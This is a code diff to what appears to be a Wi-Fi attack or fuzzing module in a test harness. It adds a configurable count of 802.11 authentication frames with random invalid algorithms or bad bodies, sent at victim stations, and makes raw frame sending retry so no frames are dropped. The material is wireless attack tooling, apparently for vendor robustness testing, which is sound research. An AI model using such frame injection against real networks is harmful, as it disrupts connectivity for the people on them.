@@ -65,6 +65,10 @@ constexpr uint16_t FUZZ_SEQ_MAX = 1;
 constexpr uint16_t FUZZ_STATUS_MIN = 1;
 constexpr uint16_t FUZZ_STATUS_MAX = 11;
 constexpr int FUZZ_STATUS_STEP_FRAMES = 100;
+// Cases VIII and X: how many frames with a random invalid auth algorithm are
+// generated per victim STA.  Not a protocol value -- just enough samples to
+// cover the 7..65535 range; override with attack_config.random_algo_frames.
+constexpr int DEFAULT_RANDOM_ALGO_FRAMES = 32;
 
 struct Config {
 	int case_id = 0;
@@ -81,6 +85,7 @@ struct Config {
 	bool capture_sae = true;
 	sae_defs::SaeGroup sae_group = sae_defs::P256;
 	int algo = 0;
+	int random_algo_frames = DEFAULT_RANDOM_ALGO_FRAMES;
 	int status_code = 0;
 	int send_confirm = DEFAULT_BAD_SEND_CONFIRM;
 	int send_interval_ms = 30'000;
@@ -107,8 +112,7 @@ size_t default_burst_size(const int case_id) {
 	switch(case_id) {
 	case 6: return 128;
 	case 12: return 25;
-	case 13: return 64;
-	default: return 64;
+	default: return 64; // includes case 13
 	}
 }
 
@@ -129,6 +133,7 @@ Config read_config(const RunStatus &rs) {
 	c.capture_sae = a.value("capture_sae", true);
 	c.sae_group = static_cast<sae_defs::SaeGroup>(a.value("sae_group", static_cast<int>(sae_defs::P256)));
 	c.algo = a.value("algo", 0);
+	c.random_algo_frames = a.value("random_algo_frames", DEFAULT_RANDOM_ALGO_FRAMES);
 	c.status_code = a.value("status_code", 0);
 	c.send_confirm = a.value("send_confirm", DEFAULT_BAD_SEND_CONFIRM);
 	c.send_interval_ms = a.value("send_interval_ms", 30'000);
@@ -139,6 +144,7 @@ Config read_config(const RunStatus &rs) {
 	if(c.case_id < 1 || c.case_id > 13) { throw run_err("vendor_specific: attack_config.case must be 1..13"); }
 	if(c.frames_per_second_limit == 0) { c.frames_per_second_limit = 1; }
 	if(c.burst_size == 0) { c.burst_size = default_burst_size(c.case_id); }
+	if(c.random_algo_frames < 1) { throw run_err("vendor_specific: attack_config.random_algo_frames must be >= 1"); }
 	if(c.sae_group != sae_defs::P256 && c.sae_group != sae_defs::P384 && c.sae_group != sae_defs::P521) {
 		throw run_err("vendor_specific: sae_group must be 19, 20 or 21");
 	}
@@ -316,7 +322,7 @@ vector<frame_raw_t> build_variants(const Config &c, const Context &ctx) {
 		for(const auto &sta: stas) {
 			out.push_back(
 				make_auth(bssid, sta, dot11::AUTH_ALG_OPEN, dot11::AUTH_SEQ_REQ, dot11::STATUS_SUCCESS, nullptr));
-			for(int i = 0; i < 32; ++i) {
+			for(int i = 0; i < c.random_algo_frames; ++i) {
 				const auto a = static_cast<uint16_t>(
 					uniform_int_distribution<int>(BAD_ALGO_MIN, numeric_limits<uint16_t>::max())(rng()));
 				out.push_back(make_auth(bssid, sta, a, dot11::AUTH_SEQ_REQ, dot11::STATUS_SUCCESS, nullptr));
@@ -335,9 +341,9 @@ vector<frame_raw_t> build_variants(const Config &c, const Context &ctx) {
 		// Qualcomm: bad auth body. variant=payload appends a SAE-like body.
 		const bool with_payload = c.variant == "payload";
 		for(const auto &sta: stas) {
-			for(int i = 0; i < 32; ++i) {
+			for(int i = 0; i < c.random_algo_frames; ++i) {
 				const auto a = static_cast<uint16_t>(
-					uniform_int_distribution<int>(BAD_BODY_ALGO_MIN, numeric_limits<uint16_t>::max())(rng()));
+					uniform_int_distribution<>(BAD_BODY_ALGO_MIN, numeric_limits<uint16_t>::max())(rng()));
 				out.push_back(make_auth(
 					bssid, sta, a, dot11::AUTH_SEQ_REQ, dot11::STATUS_SUCCESS, with_payload ? &sae : nullptr));
 			}
@@ -369,10 +375,27 @@ vector<frame_raw_t> build_variants(const Config &c, const Context &ctx) {
 	return out;
 }
 
+// Use a blocking sendto() so the kernel applies backpressure when the USB/
+// mt76x2u TX queue is full instead of returning EAGAIN and dropping frames.
 void raw_send(const int fd, const sockaddr_ll &addr, const frame_raw_t &frame) {
-	const auto sent =
-		sendto(fd, frame.data(), frame.size(), MSG_DONTWAIT, reinterpret_cast<const sockaddr *>(&addr), sizeof(addr));
-	if(sent < 0) { throw run_err("vendor_specific: sendto failed: {}", std::strerror(errno)); }
+	for(;;) {
+		const auto sent =
+			sendto(fd, frame.data(), frame.size(), 0, reinterpret_cast<const sockaddr *>(&addr), sizeof(addr));
+		if(sent >= 0) { return; }
+		const int err = errno;
+		if(err == EINTR) {
+			if(g_interrupted) { throw interrupted_err("vendor_specific sendto interrupted"); }
+			continue;
+		}
+		// Queue/QoS backpressure can still surface as EAGAIN/ENOBUFS; wait a
+		// little and retry rather than dropping the frame.
+		// On Linux EAGAIN and EWOULDBLOCK are the same value.
+		if(err == EAGAIN || err == ENOBUFS) {
+			interruptible_sleep(milliseconds(1));
+			continue;
+		}
+		throw run_err("vendor_specific: sendto failed: {}", std::strerror(err));
+	}
 }
 
 long long send_bursts(const int fd, const sockaddr_ll &addr, const vector<frame_raw_t> &variants, const Config &c,
@@ -513,7 +536,7 @@ long long send_case6(const int fd, const sockaddr_ll &addr, const ActorPtr &atta
 }
 
 Channel ap_channel(const ActorPtr &ap) {
-	const Channel ch = ap->get_channel();
+	Channel ch = ap->get_channel();
 	if(ch.ch_num != 0) { return ch; }
 	return make_channel(1);
 }
@@ -574,6 +597,7 @@ void run_attack(RunStatus &rs) {
 	result["burst_size"] = cfg.burst_size;
 	result["attack_time_sec"] = cfg.attack_time_sec;
 	vector<string> sta_strings;
+	sta_strings.reserve(ctx.stas.size());
 	for(const auto &sta: ctx.stas) { sta_strings.push_back(sta.to_string()); }
 	result["target_stas"] = sta_strings;
 	// Evaluate the attack window before the framework tears the AP down.
